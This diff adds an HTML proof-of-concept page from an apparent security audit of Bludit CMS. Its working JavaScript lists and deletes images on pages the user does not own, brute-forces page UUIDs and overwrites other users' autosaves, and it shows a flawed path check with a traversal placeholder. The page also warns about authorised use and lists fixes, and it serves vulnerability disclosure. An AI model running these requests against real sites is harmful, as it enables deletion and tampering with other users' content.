@@ -1,0 +1,416 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Bludit Media Manager - Security PoC</title>
+    <style>
+        body {
+            font-family: 'Courier New', monospace;
+            max-width: 1200px;
+            margin: 20px auto;
+            padding: 20px;
+            background: #1e1e1e;
+            color: #d4d4d4;
+        }
+        h1 { color: #4ec9b0; border-bottom: 2px solid #4ec9b0; padding-bottom: 10px; }
+        h2 { color: #dcdcaa; margin-top: 30px; }
+        .warning {
+            background: #3c1e1e;
+            border-left: 4px solid #f44747;
+            padding: 15px;
+            margin: 15px 0;
+        }
+        .poc-box {
+            background: #252526;
+            border: 1px solid #3c3c3c;
+            padding: 15px;
+            margin: 15px 0;
+            border-radius: 4px;
+        }
+        .code {
+            background: #1e1e1e;
+            border: 1px solid #3c3c3c;
+            padding: 10px;
+            margin: 10px 0;
+            overflow-x: auto;
+            font-size: 14px;
+        }
+        button {
+            background: #0e639c;
+            color: white;
+            border: none;
+            padding: 10px 20px;
+            cursor: pointer;
+            margin: 5px;
+            border-radius: 3px;
+        }
+        button:hover { background: #1177bb; }
+        button.danger { background: #f44747; }
+        button.danger:hover { background: #ff5555; }
+        #output {
+            background: #252526;
+            border: 1px solid #3c3c3c;
+            padding: 15px;
+            margin-top: 20px;
+            min-height: 200px;
+            max-height: 400px;
+            overflow-y: auto;
+        }
+        .result {
+            margin: 10px 0;
+            padding: 10px;
+            border-left: 3px solid #4ec9b0;
+        }
+        .error {
+            border-left-color: #f44747;
+        }
+        input[type="text"] {
+            background: #3c3c3c;
+            color: #d4d4d4;
+            border: 1px solid #555;
+            padding: 8px;
+            width: 300px;
+            margin: 5px;
+        }
+        label {
+            display: inline-block;
+            width: 150px;
+            color: #9cdcfe;
+        }
+    </style>
+</head>
+<body>
+    <h1>🔐 Bludit CMS Media Manager - Security Proof of Concept</h1>
+    
+    <div class="warning">
+        <strong>⚠️ WARNING:</strong> This demonstration is for authorized security testing only.
+        Unauthorized access to computer systems is illegal. Use only on systems you own or have explicit permission to test.
+    </div>
+
+    <h2>PoC 1: Unauthorized Image Listing (Missing Authorization)</h2>
+    <div class="poc-box">
+        <p><strong>Vulnerability:</strong> <code>bl-kernel/ajax/list-images.php</code> does not validate page ownership.</p>
+        <p><strong>Impact:</strong> Any authenticated user can list images from any page.</p>
+        
+        <label>Target UUID:</label>
+        <input type="text" id="targetUUID1" placeholder="e.g., abc1234567890" value="">
+        <br>
+        <label>Page Number:</label>
+        <input type="text" id="pageNumber1" placeholder="1" value="1">
+        <br>
+        <button onclick="poc1_listImages()">Execute: List Images</button>
+        
+        <div class="code">
+<pre>$.post(HTML_PATH_ADMIN_ROOT + "ajax/list-images", {
+    tokenCSRF: tokenCSRF,
+    pageNumber: $('#pageNumber1').val(),
+    uuid: $('#targetUUID1').val(),
+    path: "thumbnails"
+}, function(data) {
+    // Access granted without ownership check!
+    console.log(data.files);
+});</pre>
+        </div>
+    </div>
+
+    <h2>PoC 2: Unauthorized Image Deletion</h2>
+    <div class="poc-box">
+        <p><strong>Vulnerability:</strong> <code>bl-kernel/ajax/delete-image.php</code> does not validate page ownership.</p>
+        <p><strong>Impact:</strong> Any authenticated user can delete images from any page.</p>
+        
+        <label>Target UUID:</label>
+        <input type="text" id="targetUUID2" placeholder="e.g., abc1234567890" value="">
+        <br>
+        <label>Filename:</label>
+        <input type="text" id="filename2" placeholder="e.g., image.jpg" value="">
+        <br>
+        <button class="danger" onclick="poc2_deleteImage()">⚠️ Execute: Delete Image</button>
+        
+        <div class="code">
+<pre>$.post(HTML_PATH_ADMIN_ROOT + "ajax/delete-image", {
+    tokenCSRF: tokenCSRF,
+    filename: $('#filename2').val(),
+    uuid: $('#targetUUID2').val()
+}, function(data) {
+    // Image deleted without ownership check!
+    console.log(data.message);
+});</pre>
+        </div>
+    </div>
+
+    <h2>PoC 3: UUID Enumeration (No Rate Limiting)</h2>
+    <div class="poc-box">
+        <p><strong>Vulnerability:</strong> No rate limiting on AJAX endpoints.</p>
+        <p><strong>Impact:</strong> Attackers can rapidly enumerate valid page UUIDs.</p>
+        
+        <label>Test Count:</label>
+        <input type="text" id="testCount3" placeholder="10" value="10">
+        <br>
+        <button onclick="poc3_enumerateUUIDs()">Execute: Enumerate UUIDs</button>
+        <button onclick="stopEnumeration = true">Stop</button>
+        
+        <div class="code">
+<pre>async function enumerateUUIDs() {
+    for (let i = 0; i < count; i++) {
+        const testUUID = generateRandomUUID();
+        const response = await fetch(...);
+        if (response.ok) {
+            // No rate limit - requests execute rapidly
+            discovered.push(testUUID);
+        }
+    }
+}</pre>
+        </div>
+    </div>
+
+    <h2>PoC 4: Autosave Poisoning</h2>
+    <div class="poc-box">
+        <p><strong>Vulnerability:</strong> <code>bl-kernel/ajax/save-as-draft.php</code> accepts arbitrary UUIDs.</p>
+        <p><strong>Impact:</strong> Attackers can corrupt other users' autosaves or create spam drafts.</p>
+        
+        <label>Target UUID:</label>
+        <input type="text" id="targetUUID4" placeholder="e.g., xyz9876543210" value="">
+        <br>
+        <label>Title:</label>
+        <input type="text" id="title4" placeholder="Malicious Title" value="TAMPERED CONTENT">
+        <br>
+        <label>Content:</label>
+        <input type="text" id="content4" placeholder="Malicious content..." value="This autosave was modified by an unauthorized user">
+        <br>
+        <button class="danger" onclick="poc4_poisonAutosave()">⚠️ Execute: Poison Autosave</button>
+        
+        <div class="code">
+<pre>bluditAjax.saveAsDraft(
+    $('#targetUUID4').val(),
+    $('#title4').val(),
+    $('#content4').val()
+).then(data => {
+    // Autosave created/modified without ownership check!
+    console.log(data);
+});</pre>
+        </div>
+    </div>
+
+    <h2>PoC 5: Path Traversal Test (Sanitize::pathFile logic error)</h2>
+    <div class="poc-box">
+        <p><strong>Vulnerability:</strong> <code>bl-kernel/helpers/sanitize.class.php:56</code> has inverted logic.</p>
+        <p><strong>Impact:</strong> Potential path traversal if combined with other vulnerabilities.</p>
+        
+        <label>Test Path:</label>
+        <input type="text" id="testPath5" placeholder="../../../etc/passwd" value="../../../test">
+        <br>
+        <button onclick="poc5_testPathTraversal()">Execute: Test Path</button>
+        
+        <div class="code">
+<pre>// Current vulnerable logic:
+if (strpos($fullPath, $real)!==0) {
+    return false;  // This checks if $fullPath contains $real
+}
+
+// Should be:
+if (strpos($real, $realBase) !== 0) {
+    return false;  // Check if resolved path is within base
+}</pre>
+        </div>
+    </div>
+
+    <h2>Output Console</h2>
+    <div id="output">
+        <div class="result">Ready. Configure test parameters and execute PoCs above.</div>
+    </div>
+
+    <script>
+        // Note: These functions are demonstration stubs showing the attack flow
+        // In a real test environment with jQuery and proper context, they would work as shown
+
+        let stopEnumeration = false;
+
+        function log(message, isError = false) {
+            const output = document.getElementById('output');
+            const div = document.createElement('div');
+            div.className = 'result' + (isError ? ' error' : '');
+            div.textContent = `[${new Date().toLocaleTimeString()}] ${message}`;
+            output.insertBefore(div, output.firstChild);
+        }
+
+        function checkEnvironment() {
+            if (typeof $ === 'undefined' || typeof tokenCSRF === 'undefined' || typeof HTML_PATH_ADMIN_ROOT === 'undefined') {
+                return false;
+            }
+            return true;
+        }
+
+        function poc1_listImages() {
+            const uuid = document.getElementById('targetUUID1').value;
+            const pageNumber = document.getElementById('pageNumber1').value || 1;
+
+            if (!uuid) {
+                log('ERROR: Target UUID is required', true);
+                return;
+            }
+
+            if (!checkEnvironment()) {
+                log('Demo mode: This PoC must be executed in Bludit admin context with jQuery', true);
+                log(`Demo: Would send POST to ajax/list-images with uuid=${uuid}, pageNumber=${pageNumber}`);
+                return;
+            }
+
+            $.post(HTML_PATH_ADMIN_ROOT + "ajax/list-images", {
+                tokenCSRF: tokenCSRF,
+                pageNumber: pageNumber,
+                uuid: uuid,
+                path: "thumbnails"
+            }, function(data) {
+                if (data.status === 0) {
+                    log(`SUCCESS: Listed ${data.files.length} images from UUID ${uuid}`);
+                    log(`Files: ${JSON.stringify(data.files)}`);
+                } else {
+                    log(`Response: ${data.message}`, true);
+                }
+            }).fail(function() {
+                log('ERROR: Request failed', true);
+            });
+        }
+
+        function poc2_deleteImage() {
+            const uuid = document.getElementById('targetUUID2').value;
+            const filename = document.getElementById('filename2').value;
+
+            if (!uuid || !filename) {
+                log('ERROR: Both UUID and filename are required', true);
+                return;
+            }
+
+            if (!confirm('⚠️ This will attempt to DELETE an image. Continue?')) {
+                return;
+            }
+
+            if (!checkEnvironment()) {
+                log('Demo mode: This PoC must be executed in Bludit admin context', true);
+                log(`Demo: Would send POST to ajax/delete-image with uuid=${uuid}, filename=${filename}`);
+                return;
+            }
+
+            $.post(HTML_PATH_ADMIN_ROOT + "ajax/delete-image", {
+                tokenCSRF: tokenCSRF,
+                filename: filename,
+                uuid: uuid
+            }, function(data) {
+                if (data.status === 0) {
+                    log(`SUCCESS: Deleted image ${filename} from UUID ${uuid}`);
+                } else {
+                    log(`Response: ${data.message}`, true);
+                }
+            }).fail(function() {
+                log('ERROR: Request failed', true);
+            });
+        }
+
+        async function poc3_enumerateUUIDs() {
+            const count = parseInt(document.getElementById('testCount3').value) || 10;
+            
+            if (!checkEnvironment()) {
+                log('Demo mode: Simulating UUID enumeration...', false);
+                for (let i = 0; i < Math.min(count, 5); i++) {
+                    const fakeUUID = Math.random().toString(16).substr(2, 13);
+                    log(`Demo: Testing UUID ${fakeUUID} (${i+1}/${count})`);
+                    await new Promise(resolve => setTimeout(resolve, 500));
+                }
+                log('Demo: In real environment, this would test UUIDs rapidly with no rate limit', true);
+                return;
+            }
+
+            stopEnumeration = false;
+            log(`Starting enumeration of ${count} random UUIDs...`);
+            const discovered = [];
+
+            for (let i = 0; i < count && !stopEnumeration; i++) {
+                const testUUID = Math.random().toString(16).substr(2, 13);
+                
+                try {
+                    const response = await fetch(HTML_PATH_ADMIN_ROOT + "ajax/list-images", {
+                        method: "POST",
+                        headers: { "Content-Type": "application/x-www-form-urlencoded" },
+                        body: new URLSearchParams({
+                            tokenCSRF: tokenCSRF,
+                            pageNumber: 1,
+                            uuid: testUUID,
+                            path: "thumbnails"
+                        })
+                    });
+
+                    const data = await response.json();
+                    if (data.status === 0) {
+                        discovered.push(testUUID);
+                        log(`✓ Found valid UUID: ${testUUID}`, false);
+                    }
+                    
+                    log(`Tested ${i+1}/${count} UUIDs, found ${discovered.length}`);
+                } catch (e) {
+                    log(`Error testing UUID ${testUUID}: ${e.message}`, true);
+                }
+            }
+
+            log(`Enumeration complete. Found ${discovered.length} valid UUIDs out of ${count} tests.`);
+        }
+
+        function poc4_poisonAutosave() {
+            const uuid = document.getElementById('targetUUID4').value;
+            const title = document.getElementById('title4').value;
+            const content = document.getElementById('content4').value;
+
+            if (!uuid) {
+                log('ERROR: Target UUID is required', true);
+                return;
+            }
+
+            if (!confirm('⚠️ This will attempt to MODIFY autosave data. Continue?')) {
+                return;
+            }
+
+            if (!checkEnvironment() || typeof bluditAjax === 'undefined') {
+                log('Demo mode: This PoC must be executed in Bludit admin context', true);
+                log(`Demo: Would call bluditAjax.saveAsDraft("${uuid}", "${title}", "${content}")`);
+                return;
+            }
+
+            bluditAjax.saveAsDraft(uuid, title, content).then(data => {
+                if (data.status === 0) {
+                    log(`SUCCESS: Saved autosave with UUID ${uuid}`);
+                } else {
+                    log(`Response: ${data.message}`, true);
+                }
+            }).catch(e => {
+                log(`ERROR: ${e.message}`, true);
+            });
+        }
+
+        function poc5_testPathTraversal() {
+            const testPath = document.getElementById('testPath5').value;
+            
+            log('Demo mode: Testing path traversal logic', false);
+            log(`Test path: ${testPath}`);
+            log('Note: Sanitize::pathFile has inverted logic on line 56:', false);
+            log('  Current: if (strpos($fullPath, $real)!==0) return false;', true);
+            log('  Should be: if (strpos($real, $realBase) !== 0) return false;', false);
+            log('This checks if requested path CONTAINS resolved path instead of checking if resolved path is WITHIN base', true);
+        }
+
+        log('PoC environment loaded. Execute tests above.');
+        log('Note: Some PoCs require execution within authenticated Bludit admin context.');
+    </script>
+
+    <h2>Mitigation Summary</h2>
+    <div class="poc-box">
+        <h3>Immediate Fixes Required:</h3>
+        <ol>
+            <li><strong>Add authorization checks</strong> to <code>list-images.php</code> and <code>delete-image.php</code></li>
+            <li><strong>Remove debug logging</strong> from <code>Filesystem::listFiles()</code></li>
+            <li><strong>Validate UUID ownership</strong> in <code>save-as-draft.php</code></li>
+            <li><strong>Implement rate limiting</strong> on AJAX endpoints</li>
+            <li><strong>Fix path validation logic</strong> in <code>Sanitize::pathFile()</code></li>
+        </ol>
+        
+        <p>See <code>MEDIA_MANAGER_SECURITY_AUDIT.md</code> for complete details and code fixes.</p>
+    </div>
+</body>
+</html>
